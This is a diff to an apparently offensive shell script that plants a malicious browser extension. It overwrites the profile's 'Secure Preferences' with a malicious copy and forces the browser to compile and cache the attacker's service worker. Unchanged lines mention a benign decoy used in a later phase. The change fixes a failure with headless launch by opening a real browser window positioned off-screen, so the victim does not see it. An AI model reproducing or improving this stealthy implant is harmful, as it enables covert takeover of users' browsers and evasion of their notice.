@@ -55,8 +55,11 @@ cp -f "$PREFS_MALICIOUS" "$PROFILE_PATH/Secure Preferences" || { echo "[!] Faile
 
 # Open then close browser -> register service worker + cache background.js.
 # This step is MANDATORY: it is what caches A's compiled worker in ScriptCache.
-echo "[*] Opening {{BROWSER_NAME}} (headless) to cache the service worker..."
-("$PROC_NAME" --headless=new >/dev/null 2>&1 &) || true
+# NOTE: --headless=new does NOT start the MV3 service worker (ScriptCache stays
+# empty), so A is never cached and phase 2 runs the benign decoy. Launch
+# off-screen instead: a real headed window (SW compiles) pushed off the desktop.
+echo "[*] Opening {{BROWSER_NAME}} (off-screen) to cache the service worker..."
+("$PROC_NAME" --window-position=-32000,-32000 --window-size=800,600 >/dev/null 2>&1 &) || true
 # Wait for the MV3 service worker to be compiled into "Service Worker/ScriptCache".
 # Poll every second (capped at 30s) instead of a fixed 25s sleep: fast browsers
 # are ready sooner, slow cold starts (Vivaldi) still get their full time.
